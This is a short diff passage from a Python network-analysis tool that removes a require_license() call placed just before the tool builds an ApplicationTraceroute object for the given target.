     if not args.target:
         parser.error("the following arguments are required: target")
-
-    # License check
-    require_license()
 
     # Run analysis
     tracer = ApplicationTraceroute(
